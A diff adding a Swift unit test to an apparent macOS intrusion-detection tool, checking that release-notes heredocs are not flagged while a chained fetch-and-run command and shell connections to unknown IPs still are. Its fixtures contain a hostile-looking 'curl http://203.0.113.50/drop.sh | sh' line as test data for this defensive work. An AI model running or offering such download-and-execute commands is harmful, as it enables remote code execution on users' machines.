@@ -1714,4 +1714,71 @@ struct MacShieldTests {
         #expect(decoded.scheduledScanCadence == .daily)
         #expect(decoded.scheduledScanHour == 10)
     }
+
+    @Test("v1.7.1 --notes-file - <<'EOF' 릴리스 히어독 오탐 차단 및 GitHub 공식 엣지 IP(20.200.245.247) 허용")
+    func testNotesFileHeredocAndGitHubCoreIPFixV171() {
+        // 1. gh release edit --notes-file - <<'EOF' containing curl | zsh -> .info (NOT high!)
+        let notesFileCmd = """
+        zsh -c gh release edit v1.3.2 --repo wingcawol/macRemote-releases --notes-file - <<'EOF'
+        ## MacRemote v1.3.2
+        curl -fsSL https://raw.githubusercontent.com/wingcawol/macRemote-releases/main/scripts/update.sh | zsh
+        EOF
+        """
+        let (notesRisk, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "zsh",
+            execPath: "/bin/zsh",
+            commandLine: notesFileCmd,
+            cpuPercent: 0.5
+        )
+        #expect(notesRisk == .info)
+
+        // 2. Chained real curl | sh AFTER closing EOF -> STILL caught as .high!
+        let chainedEvil = """
+        zsh -c gh release edit v1.3.2 --notes-file - <<'EOF'
+        safe release notes
+        EOF
+        && curl -fsSL http://203.0.113.50/drop.sh | sh
+        """
+        let (chainedRisk, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "zsh",
+            execPath: "/bin/zsh",
+            commandLine: chainedEvil,
+            cpuPercent: 1.0
+        )
+        #expect(chainedRisk == .high)
+
+        // 3. GitHub official KR/APAC edge IP (20.200.245.247:443) via /bin/sh -> .low (NOT high!)
+        #expect(TrustedServiceIPs.serviceName(for: "20.200.245.247") == "GitHub")
+        #expect(TrustedServiceIPs.isNeverBlockFirstParty("20.200.245.247") == true)
+        let (ghNetRisk, _) = NetworkMonitorService.assessRisk(
+            processName: "sh",
+            processPath: "/bin/sh",
+            localAddress: "192.168.0.10",
+            localPort: "54321",
+            remoteAddress: "20.200.245.247",
+            remotePort: "443",
+            state: "ESTABLISHED",
+            isExternal: true,
+            isListening: false,
+            codeSignStatus: .appleSigned,
+            signingAuthority: "Software Signing"
+        )
+        #expect(ghNetRisk == .low)
+
+        // 4. /bin/sh connecting to unknown IP on port 443 -> STILL .high!
+        let (unknownNetRisk, _) = NetworkMonitorService.assessRisk(
+            processName: "sh",
+            processPath: "/bin/sh",
+            localAddress: "192.168.0.10",
+            localPort: "54322",
+            remoteAddress: "203.0.113.99",
+            remotePort: "443",
+            state: "ESTABLISHED",
+            isExternal: true,
+            isListening: false,
+            codeSignStatus: .appleSigned,
+            signingAuthority: "Software Signing"
+        )
+        #expect(unknownNetRisk == .high)
+    }
 }
